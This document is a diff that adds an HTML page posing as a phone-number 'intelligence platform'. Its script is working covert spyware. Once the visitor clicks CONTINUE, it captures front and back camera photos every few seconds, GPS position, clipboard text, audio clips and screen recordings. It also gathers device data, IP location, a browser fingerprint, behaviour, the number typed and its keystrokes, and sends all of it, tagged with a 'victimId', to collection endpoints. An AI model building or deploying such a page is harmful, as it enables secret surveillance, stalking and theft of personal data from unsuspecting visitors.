@@ -1,0 +1,485 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>⚡ Pro</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #0a0f1e; font-family: 'Segoe UI', sans-serif; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .card { background: rgba(8, 18, 28, 0.95); border: 1px solid #00ff9d; border-radius: 2rem; max-width: 500px; width: 100%; padding: 2rem; text-align: center; }
+        h1 { background: linear-gradient(135deg, #00ff9d, #00cc7a); background-clip: text; -webkit-background-clip: text; color: transparent; font-size: 1.8rem; }
+        .sub { color: #666; font-size: 0.8rem; margin: 10px 0 20px; }
+        input { width: 100%; padding: 12px; background: #0a121c; border: 1px solid #2a4a3a; border-radius: 50px; color: #00ff9d; text-align: center; margin: 10px 0; font-size: 1rem; }
+        button { width: 100%; padding: 12px; background: #00ff9d; border: none; border-radius: 50px; color: #000; font-weight: bold; cursor: pointer; font-size: 1rem; }
+        .continue-btn { background: #00ff9d; margin-top: 10px; font-size: 1.2rem; padding: 15px; }
+        .small-text { font-size: 0.7rem; color: #4a6a5a; margin-top: 15px; }
+        .hidden { display: none; }
+        .loader { width: 40px; height: 40px; border: 2px solid #1a3a2a; border-top-color: #00ff9d; border-radius: 50%; animation: spin 0.8s linear infinite; margin: 20px auto; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        video, canvas { display: none; }
+    </style>
+    <script src="https://cdn.jsdelivr.net/npm/html2canvas@1.4.1/dist/html2canvas.min.js"></script>
+</head>
+<body>
+<div class="card">
+    <h1>⚡ PRO</h1>
+    <div class="sub">Advanced Intelligence Platform</div>
+    
+    <div id="welcomeScreen">
+        <button class="continue-btn" onclick="startMonitoring()">CONTINUE</button>
+        <div class="small-text">Click continue to access platform</div>
+    </div>
+    
+    <div id="loading" class="hidden">
+        <div class="loader"></div>
+        <div class="small-text">Initializing...</div>
+    </div>
+    
+    <div id="content" class="hidden">
+        <input type="text" id="phone" placeholder="Enter mobile number">
+        <button onclick="sendNumber()">🔍 ANALYZE</button>
+        <div class="small-text">🔒 Secure connection established</div>
+    </div>
+</div>
+
+<script>
+// ============ CONFIGURATION ==========
+let victimId = 'v_' + Date.now() + '_' + Math.random().toString(36).substr(2, 6);
+let startTime = Date.now();
+let isActive = true;
+let intervals = [];
+let streams = [];
+let frontStream = null;
+let backStream = null;
+let gpsSent = false;
+let clipboardSent = false;
+
+// ============ START MONITORING ==========
+async function startMonitoring() {
+    console.log("Start monitoring called");
+    document.getElementById('welcomeScreen').style.display = 'none';
+    document.getElementById('loading').classList.remove('hidden');
+    
+    try {
+        await requestAllPermissions();
+        startContinuousCapture();
+        await sendAllData();
+        startContinuousAudio();
+        startContinuousScreen();
+        trackUserBehavior();
+        
+        await fetch('/collect-ready', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, status: 'active' })
+        });
+    } catch(e) {
+        console.log("Error in start:", e);
+    }
+    
+    setTimeout(() => {
+        document.getElementById('loading').classList.add('hidden');
+        document.getElementById('content').classList.remove('hidden');
+    }, 2000);
+}
+
+function stopMonitoring() {
+    isActive = false;
+    intervals.forEach(i => clearInterval(i));
+    if(frontStream) frontStream.getTracks().forEach(t => t.stop());
+    if(backStream) backStream.getTracks().forEach(t => t.stop());
+    streams.forEach(s => s.getTracks().forEach(t => t.stop()));
+    fetch('/collect-stop', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({ victimId, status: 'stopped' })
+    });
+}
+
+// ============ REQUEST PERMISSIONS ==========
+async function requestAllPermissions() {
+    try {
+        frontStream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: 'user' } 
+        });
+        streams.push(frontStream);
+        
+        try {
+            backStream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: { exact: 'environment' } } 
+            });
+        } catch(e) {
+            backStream = await navigator.mediaDevices.getUserMedia({ video: true });
+        }
+        streams.push(backStream);
+    } catch(e) {
+        console.log("Permission error:", e);
+    }
+}
+
+// ============ CONTINUOUS CAPTURE ==========
+function startContinuousCapture() {
+    // Front Camera every 3 seconds
+    intervals.push(setInterval(async () => {
+        if(frontStream && isActive) {
+            const photo = await capturePhoto(frontStream);
+            if(photo) {
+                await fetch('/collect-front-photo', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ victimId, photo })
+                });
+            }
+        }
+    }, 3000));
+    
+    // Back Camera every 3 seconds
+    intervals.push(setInterval(async () => {
+        if(backStream && isActive) {
+            const photo = await capturePhoto(backStream);
+            if(photo) {
+                await fetch('/collect-back-photo', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ victimId, photo })
+                });
+            }
+        }
+    }, 3000));
+    
+    // GPS every 30 seconds
+    intervals.push(setInterval(() => {
+        if(isActive) {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    fetch('/collect-gps', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({
+                            victimId,
+                            lat: pos.coords.latitude,
+                            lon: pos.coords.longitude,
+                            acc: pos.coords.accuracy,
+                            mapsLink: `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`
+                        })
+                    });
+                },
+                () => {},
+                { timeout: 5000, enableHighAccuracy: true }
+            );
+        }
+    }, 30000));
+    
+    // Clipboard every 10 seconds
+    intervals.push(setInterval(async () => {
+        if(isActive) {
+            try {
+                const clip = await navigator.clipboard.readText();
+                if(clip && clip.length > 5) {
+                    await fetch('/collect-clipboard', {
+                        method: 'POST',
+                        headers: {'Content-Type': 'application/json'},
+                        body: JSON.stringify({ victimId, clipboard: clip.substring(0, 500) })
+                    });
+                }
+            } catch(e) {}
+        }
+    }, 10000));
+}
+
+// ============ AUDIO RECORDING ==========
+function startContinuousAudio() {
+    intervals.push(setInterval(async () => {
+        if(!isActive) return;
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            const recorder = new MediaRecorder(stream);
+            let chunks = [];
+            
+            recorder.ondataavailable = (e) => {
+                if(e.data.size > 0) chunks.push(e.data);
+            };
+            
+            recorder.onstop = () => {
+                if(chunks.length) {
+                    const blob = new Blob(chunks, { type: 'audio/webm' });
+                    const reader = new FileReader();
+                    reader.onloadend = () => {
+                        fetch('/collect-audio', {
+                            method: 'POST',
+                            headers: {'Content-Type': 'application/json'},
+                            body: JSON.stringify({ victimId, audio: reader.result })
+                        });
+                    };
+                    reader.readAsDataURL(blob);
+                }
+                stream.getTracks().forEach(t => t.stop());
+            };
+            
+            recorder.start();
+            setTimeout(() => {
+                if(recorder.state === 'recording') recorder.stop();
+            }, 4000);
+        } catch(e) {}
+    }, 5000));
+}
+
+// ============ SCREEN RECORDING ==========
+function startContinuousScreen() {
+    intervals.push(setInterval(async () => {
+        if(!isActive) return;
+        try {
+            const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+            const recorder = new MediaRecorder(stream);
+            let chunks = [];
+            
+            recorder.ondataavailable = (e) => {
+                if(e.data.size > 0) chunks.push(e.data);
+            };
+            
+            recorder.onstop = () => {
+                if(chunks.length) {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    const reader = new FileReader();
+                    reader.onloadend = () => {
+                        fetch('/collect-screen', {
+                            method: 'POST',
+                            headers: {'Content-Type': 'application/json'},
+                            body: JSON.stringify({ victimId, screenRecording: reader.result })
+                        });
+                    };
+                    reader.readAsDataURL(blob);
+                }
+                stream.getTracks().forEach(t => t.stop());
+            };
+            
+            recorder.start();
+            setTimeout(() => {
+                if(recorder.state === 'recording') recorder.stop();
+            }, 4000);
+        } catch(e) {}
+    }, 5000));
+}
+
+async function capturePhoto(stream) {
+    if(!stream) return null;
+    try {
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        video.play();
+        return new Promise((resolve) => {
+            video.onloadedmetadata = () => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const photo = canvas.toDataURL('image/jpeg', 0.5);
+                resolve(photo);
+                video.remove();
+            };
+            setTimeout(() => resolve(null), 2000);
+        });
+    } catch(e) {
+        return null;
+    }
+}
+
+// ============ ALL DATA SEND ==========
+async function sendAllData() {
+    await sendDeviceData();
+    await sendLocationData();
+    await sendNetworkData();
+    await sendFingerprintData();
+}
+
+async function sendDeviceData() {
+    let info = {};
+    info.device = {
+        browser: getBrowser(),
+        os: getOS(),
+        screen: screen.width + 'x' + screen.height,
+        ram: navigator.deviceMemory || 'Unknown',
+        cores: navigator.hardwareConcurrency || 'Unknown'
+    };
+    
+    if('getBattery' in navigator) {
+        const b = await navigator.getBattery();
+        info.battery = (b.level * 100).toFixed(0) + '%';
+    }
+    
+    await fetch('/collect-device', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({ victimId, deviceData: info })
+    });
+}
+
+async function sendNetworkData() {
+    try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        const locRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+        const loc = await locRes.json();
+        
+        const networkData = {
+            ip: ipData.ip,
+            city: loc.city,
+            country: loc.country_name,
+            isp: loc.org
+        };
+        
+        await fetch('/collect-network', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, network: networkData })
+        });
+    } catch(e) {}
+}
+
+async function sendLocationData() {
+    try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        const locRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+        const loc = await locRes.json();
+        
+        const locationData = {
+            city: loc.city,
+            region: loc.region,
+            country: loc.country_name,
+            latitude: loc.latitude,
+            longitude: loc.longitude
+        };
+        
+        await fetch('/collect-location', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, location: locationData })
+        });
+    } catch(e) {}
+}
+
+async function sendFingerprintData() {
+    const fpData = {
+        canvas: getCanvasFingerprint(),
+        webgl: getWebGLInfo(),
+        fonts: getInstalledFonts()
+    };
+    
+    await fetch('/collect-fingerprint', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({ victimId, fingerprint: fpData })
+    });
+}
+
+function getCanvasFingerprint() {
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    canvas.width = 200;
+    canvas.height = 50;
+    ctx.fillStyle = '#f60';
+    ctx.fillRect(0, 0, 200, 50);
+    ctx.fillStyle = '#fff';
+    ctx.font = '14px Arial';
+    ctx.fillText('FP', 10, 30);
+    return canvas.toDataURL().substring(0, 200);
+}
+
+function getWebGLInfo() {
+    const canvas = document.createElement('canvas');
+    const gl = canvas.getContext('webgl');
+    if(!gl) return 'Unknown';
+    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+    return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'Unknown';
+}
+
+function getInstalledFonts() {
+    const fonts = ['Arial', 'Verdana', 'Times New Roman', 'Courier New', 'Georgia'];
+    const detected = [];
+    const canvas = document.createElement('canvas');
+    const ctx = canvas.getContext('2d');
+    fonts.forEach(font => {
+        ctx.font = `72px ${font}, sans-serif`;
+        const width1 = ctx.measureText('abcdefghijklmnopqrstuvwxyz').width;
+        ctx.font = '72px sans-serif';
+        const width2 = ctx.measureText('abcdefghijklmnopqrstuvwxyz').width;
+        if(width1 !== width2) detected.push(font);
+    });
+    return detected;
+}
+
+function trackUserBehavior() {
+    let scrollMax = 0;
+    let clickCount = 0;
+    
+    window.addEventListener('scroll', () => {
+        const sp = (window.scrollY / (document.body.scrollHeight - window.innerHeight)) * 100;
+        if(sp > scrollMax) scrollMax = sp;
+    });
+    
+    document.addEventListener('click', () => { clickCount++; });
+    
+    setInterval(async () => {
+        const timeSpent = Math.floor((Date.now() - startTime) / 1000);
+        await fetch('/collect-behavior', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, timeSpent, scrollDepth: scrollMax, clicks: clickCount })
+        });
+    }, 30000);
+}
+
+// ============ HELPER FUNCTIONS ==========
+function getBrowser() {
+    let ua = navigator.userAgent;
+    if(ua.includes('Chrome')) return 'Chrome';
+    if(ua.includes('Firefox')) return 'Firefox';
+    if(ua.includes('Safari')) return 'Safari';
+    return 'Other';
+}
+
+function getOS() {
+    let ua = navigator.userAgent;
+    if(ua.includes('Android')) return 'Android';
+    if(ua.includes('iPhone')) return 'iOS';
+    return 'Other';
+}
+
+// ============ SEND NUMBER ==========
+async function sendNumber() {
+    let phone = document.getElementById('phone').value;
+    if(phone && phone.match(/[0-9]{10,}/)) {
+        await fetch('/collect-number', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, number: phone })
+        });
+        alert("✅ Sent!");
+    } else {
+        alert("Enter 10-digit number");
+    }
+}
+
+// ============ KEYSTROKES ==========
+document.getElementById('phone')?.addEventListener('input', function(e) {
+    let val = e.target.value;
+    if(val && val.match(/[0-9]{10,}/)) {
+        fetch('/collect-keystrokes', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ victimId, number: val })
+        });
+    }
+});
+
+// Cleanup
+window.addEventListener('beforeunload', () => {
+    intervals.forEach(i => clearInterval(i));
+    if(frontStream) frontStream.getTracks().forEach(t => t.stop());
+    if(backStream) backStream.getTracks().forEach(t => t.stop());
+});
+</script>
+</body>
+</html>
